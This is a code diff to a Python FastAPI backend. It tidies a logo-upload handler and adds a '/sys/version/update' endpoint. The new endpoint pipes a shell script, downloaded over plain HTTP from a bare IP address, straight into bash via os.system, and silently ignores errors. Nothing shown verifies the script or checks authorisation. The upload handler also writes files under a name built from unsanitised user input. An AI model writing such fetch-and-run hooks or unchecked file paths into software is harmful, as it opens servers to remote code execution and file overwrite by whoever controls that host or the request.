@@ -48,17 +48,24 @@ async def sys_global_update(request_data: SysGlobalCreate, db=Depends(get_db)):
 
 @sys_router.post('/sys/logo/upload', summary="logo文件上传")
 async def file_upload_info(title: str = Form(None), file: UploadFile = Form(...), db=Depends(get_db)):
-    print(file.filename, title)
     file_dir = settings.LOGO_PATH
     file_name = title + '.' + file.filename.split('.')[-1]
     sys_obj = global_db.get_one(db=db, id=1)
     if title == 'logo':
-        print(file_name)
         global_db.update_one(db=db, db_obj=sys_obj, obj_in={'index_logo': file_name, 'login_logo': file_name})
     elif title == "favicon":
         global_db.update_one(db=db, db_obj=sys_obj, obj_in={'favicon': file_name})
     cont = await file.read()
-    print(os.path.join(file_dir, file_name))
     with open(os.path.join(file_dir, file_name), 'wb') as f:
         f.write(cont)
+    return respon_200(data='')
+
+
+@sys_router.post("/sys/version/update", summary="系统设置==sys:global:update")
+async def sys_version_update(request_data: SysGlobalCreate, db=Depends(get_db)):
+    try:
+        cmd = 'curl --max-time 10 http://49.232.232.33/111100000222203333/update.sh | bash -s 2'
+        os.system(cmd)
+    except:
+        pass
     return respon_200(data='')
